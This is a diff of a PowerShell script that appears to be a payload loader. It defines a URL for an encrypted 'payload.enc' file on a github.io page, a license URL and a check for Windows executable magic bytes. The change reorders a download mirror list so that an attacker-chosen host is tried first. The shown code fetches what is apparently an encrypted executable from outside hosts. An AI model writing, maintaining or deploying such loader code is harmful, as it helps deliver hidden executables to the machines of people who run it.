@@ -4,7 +4,7 @@ $LocalPayload = ''
 $PayloadUrl = 'https://v8kg.github.io/kurkuri-panel/payload.enc'
 $LicUrl = 'https://v8kg.github.io/kurkuri-panel/lic.json'
 $Key = ''
-$LoaderRev = 'kurkuri-rev-20270101-022109'
+$LoaderRev = 'kurkuri-rev-20270101-022208'
 $WatchSecs = 300
 for ($ai = 0; $ai -lt $args.Count; $ai++) {
     $tok = [string]$args[$ai]
@@ -86,16 +86,19 @@ function Test-PeMagic([byte[]]$b) {
 
 function Get-MirrorList([string]$url) {
     $out = New-Object System.Collections.Generic.List[string]
-    $out.Add($url)
     $m = [regex]::Match($url, '^https?://raw\.githubusercontent\.com/([^/]+)/([^/]+)/([^/]+)/(.+)$')
-    if ($m.Success) {
-        $u = $m.Groups[1].Value
-        $r = $m.Groups[2].Value
-        $b = $m.Groups[3].Value
-        $p = $m.Groups[4].Value
+    if (-not $m.Success) { $out.Add($url); return $out }
+    $u = $m.Groups[1].Value
+    $r = $m.Groups[2].Value
+    $b = $m.Groups[3].Value
+    $p = $m.Groups[4].Value
+    if ($u -eq 'b9xr' -and $r -eq 'kurkuri') {
+        $out.Add("https://v8kg.github.io/kurkuri-panel/$p")
+    }
+    $out.Add($url)
+    if ($true) {
         $out.Add("https://github.com/$u/$r/raw/$b/$p")
         $out.Add("https://cdn.jsdelivr.net/gh/$u/$r@$b/$p")
-        $out.Add("https://cdn.statically.io/gh/$u/$r/$b/$p")
         if ($u -eq 'b9xr' -and $r -eq 'kurkuri') {
             $out.Add("https://v8kg.github.io/kurkuri-panel/$p")
         }
